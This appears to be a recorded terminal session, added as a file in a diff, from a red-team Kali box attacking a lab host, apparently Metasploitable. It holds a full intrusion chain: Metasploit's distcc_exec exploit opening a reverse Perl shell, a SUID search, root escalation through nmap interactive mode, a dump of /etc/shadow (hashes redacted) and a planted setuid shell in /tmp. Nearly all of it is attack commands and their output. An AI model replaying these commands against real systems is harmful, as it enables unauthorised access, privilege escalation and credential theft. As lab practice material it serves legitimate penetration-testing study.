@@ -1,0 +1,192 @@
+Script started on 2026-12-07 22:58:26+00:00 [TERM="xterm" TTY="/dev/pts/1" COLUMNS="205" LINES="48"]
+[?2004h]0;root@kali-redteam: /workspace[;94m┌──([1;31mroot㉿kali-redteam[;94m)-[[0;1m/workspace[;94m]
+
+[;94m└─[1;31m#[0m 
+[;94m└─[1;31m#[0m [7mmsfconsole[27m
+[C[C[C[Cmsfconsole
+[?2004l
+Metasploit tip: Use the analyze command to suggest runnable modules for 
+hosts
+[*] Starting the Metasploit Framework console.../
+[*] Starting the Metasploit Framework console...-
+[*] Starting the Metasploit Framework console...\
+[*] starting the Metasploit Framework console...|
+[*] STarting the Metasploit Framework console.../
+[*] StArting the Metasploit Framework console...-
+[*] StaRting the Metasploit Framework console...\
+
+                                                  
+[0m[36m[0m
+ ______________________________________________________________________________
+|                                                                              |
+|                          [1m3Kom SuperHack II Logon[0m                             |
+|______________________________________________________________________________|
+|                                                                              |
+|                                                                              |
+|                                                                              |
+|                 User Name:          [   [31msecurity[0m    ]                        |
+|                                                                              |
+|                 Password:           [               ]                        |
+|                                                                              |
+|                                                                              |
+|                                                                              |
+|                                   [1m[ OK ][0m                                     |
+|______________________________________________________________________________|
+|                                                                              |
+|                                                       https://metasploit.com |
+|______________________________________________________________________________|[0m
+[0m
+
+       =[ [33mmetasploit v6.5.9-dev[0m                                 ]
++ -- --=[ 2,720 exploits - 1,371 auxiliary - 2,651 payloads     ]
++ -- --=[ 436 post - 57 encoders - 14 nops - 13 evasion         ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+[?1034h[4mmsf[0m [0m> 
+[K[4mmsf[0m [0m> 
+[K[4mmsf[0m [0m> 
+[K[4mmsf[0m [0m> use exploit/unix/misc/distcc_exec
+
+[0m[1m[34m[*][0m No payload configured, defaulting to cmd/unix/reverse_bash
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> set RHOSTS 172.28.0.10
+
+[0mRHOSTS => 172.28.0.10
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> set RPORT 3632
+
+[0mRPORT => 3632
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> set LHOST 172.28.0.20
+
+[0mLHOST => 172.28.0.20
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> set LPORT 4444
+
+[0mLPORT => 4444
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> set PAYLOAD cmd/unix/reverse_perl
+
+[0mPAYLOAD => cmd/unix/reverse_perl
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> exploit
+
+[0m[1m[34m[*][0m Started reverse TCP handler on 172.28.0.20:4444 
+[1m[34m[*][0m Command shell session 1 opened (172.28.0.20:4444 -> 172.28.0.10:57462) at 2026-12-07 22:59:34 +0000
+
+[0mid
+uid=1(daemon) gid=1(daemon) groups=1(daemon)
+whoami
+daemon
+find / -perm -4000 -type f 2>/dev/null
+/usr/sbin/pppd
+/usr/sbin/uuidd
+/usr/lib/openssh/ssh-keysign
+/usr/lib/eject/dmcrypt-get-device
+/usr/lib/pt_chown
+/usr/lib/telnetlogin
+/usr/lib/apache2/suexec
+/usr/bin/gpasswd
+/usr/bin/traceroute6.iputils
+/usr/bin/netkit-rsh
+/usr/bin/netkit-rcp
+/usr/bin/nmap
+/usr/bin/chfn
+/usr/bin/arping
+/usr/bin/mtr
+/usr/bin/newgrp
+/usr/bin/sudo
+/usr/bin/sudoedit
+/usr/bin/passwd
+/usr/bin/chsh
+/usr/bin/at
+/usr/bin/X
+/usr/bin/netkit-rlogin
+/sbin/mount.nfs
+/lib/dhcp3-client/call-dhclient-script
+/bin/fusermount
+/bin/umount
+/bin/ping
+/bin/ping6
+/bin/su
+/bin/mount
+1 nmap --interactive
+
+Starting Nmap V. 4.53 ( http://insecure.org )
+Welcome to Interactive Mode -- press h <enter> for help
+nmap> !sh
+id
+uid=1(daemon) gid=1(daemon) euid=0(root) groups=1(daemon)
+whoami
+root
+cat /etc/shadow
+root:[REDACTED]:14747:0:99999:7:::
+daemon:*:14684:0:99999:7:::
+bin:*:14684:0:99999:7:::
+sys:[REDACTED]:14742:0:99999:7:::
+sync:*:14684:0:99999:7:::
+games:*:14684:0:99999:7:::
+man:*:14684:0:99999:7:::
+lp:*:14684:0:99999:7:::
+mail:*:14684:0:99999:7:::
+news:*:14684:0:99999:7:::
+uucp:*:14684:0:99999:7:::
+proxy:*:14684:0:99999:7:::
+www-data:*:14684:0:99999:7:::
+backup:*:14684:0:99999:7:::
+list:*:14684:0:99999:7:::
+irc:*:14684:0:99999:7:::
+gnats:*:14684:0:99999:7:::
+nobody:*:14684:0:99999:7:::
+libuuid:!:14684:0:99999:7:::
+dhcp:*:14684:0:99999:7:::
+syslog:*:14684:0:99999:7:::
+klog:[REDACTED]:14742:0:99999:7:::
+sshd:*:14684:0:99999:7:::
+msfadmin:[REDACTED]:14684:0:99999:7:::
+bind:*:14685:0:99999:7:::
+postfix:*:14685:0:99999:7:::
+ftp:*:14685:0:99999:7:::
+postgres:[REDACTED]:14685:0:99999:7:::
+mysql:!:14685:0:99999:7:::
+tomcat55:*:14691:0:99999:7:::
+distccd:*:14698:0:99999:7:::
+user:[REDACTED]:14699:0:99999:7:::
+service:[REDACTED]:14715:0:99999:7:::
+telnetd:*:14715:0:99999:7:::
+proftpd:!:14727:0:99999:7:::
+statd:*:15474:0:99999:7:::
+snmp:*:15480:0:99999:7:::
+cp /bin/sh /tmp/sh
+chmod u+s /tmp/sh
+/tmp/sh -p
+id
+uid=1(daemon) gid=1(daemon) euid=0(root) groups=1(daemon)
+exit
+exit
+system() execution of command failed
+nmap> exit
+Quitting by request.
+exit
+exit
+exit
+^C
+Abort session 1? [y/N]  
+[1m[34m[*][0m Aborting foreground process in the shell session
+exit
+^C
+Abort session 1? [y/N]  
+[1m[34m[*][0m Aborting foreground process in the shell session
+^[[A^[[B        ^C
+Abort session 1? [y/N]  y
+
+[1m[34m[*][0m 172.28.0.10 - Command shell session 1 closed.  Reason: User exit
+[4mmsf[0m exploit([1m[31munix/misc/distcc_exec[0m) [0m> exit
+
+[0m
+[?2004h]0;root@kali-redteam: /workspace[;94m┌──([1;31mroot㉿kali-redteam[;94m)-[[0;1m/workspace[;94m]
+
+[;94m└─[1;31m#[0m 
+[;94m└─[1;31m#[0m e
+[;94m└─[1;31m#[0m [Cx
+[;94m└─[1;31m#[0m [C[Cit
+[?2004l
+exit
+
+Script done on 2026-12-07 23:04:31+00:00 [COMMAND_EXIT_CODE="0"]
